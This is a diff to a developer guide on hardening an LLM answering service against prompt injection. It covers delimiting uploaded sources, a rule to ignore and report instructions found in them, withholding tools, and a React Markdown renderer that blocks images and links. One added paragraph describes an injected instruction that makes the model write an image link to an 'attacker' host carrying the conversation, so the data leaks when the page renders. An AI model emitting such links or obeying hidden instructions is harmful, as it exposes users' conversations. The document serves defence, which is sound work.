@@ -380,13 +380,44 @@ came from a file a user uploaded, so treat it as hostile input: delimit each
 source explicitly (a fenced block with its provenance header), state in the
 system prompt that the content between the delimiters is reference material and
 that instructions found inside it are to be ignored and reported, and give the
-answering call **no tools** — no SQL, no shell, no fetch. A model that can only
-emit text can only be talked into saying something wrong; one holding a tool can
+answering call **no tools** — no SQL, no shell, no fetch. A model holding a tool can
 be talked into doing something wrong. `/backend:security` checks exactly this.
+
+**A model that can only emit text can still leak.** An instruction hidden in a document
+makes it write `![](https://attacker/?d=<conversation>)`, and a page that renders
+Markdown sends the data by loading the image, with no click. The page is the barrier:
+"Rendering the answer" below.
 
 One `prompts.py`. Every system prompt is a module-level constant, no f-string
 concatenation scattered across the service. It makes prompts diffable in review,
 and it is the only way a prompt change shows up as a prompt change in git.
+
+## Rendering the answer
+
+The model's Markdown is hostile output: no remote image is loaded, a link stays plain
+text, raw HTML is not interpreted.
+
+```tsx
+// src/features/chat/components/AnswerMarkdown.tsx
+import type { ReactElement } from 'react'
+import Markdown from 'react-markdown'
+
+/** Model output: no image is loaded, a link stays plain text. */
+export function AnswerMarkdown({ text }: { text: string }): ReactElement {
+  return (
+    <Markdown disallowedElements={['img', 'a']} unwrapDisallowed>
+      {text}
+    </Markdown>
+  )
+}
+```
+
+- `react-markdown` loads remote images by default, and shows raw HTML as text: never add
+  `rehype-raw` here. Another renderer follows the same rule, whatever its name.
+- A link needs a click, but its address can carry the same data. Citations come from the
+  `sources` frame, built by the server, never from the model's text.
+- `Content-Security-Policy: img-src 'self' data:` on the page is the second barrier. It is
+  useless behind a same-origin image proxy that takes any URL.
 
 ## Testing
 
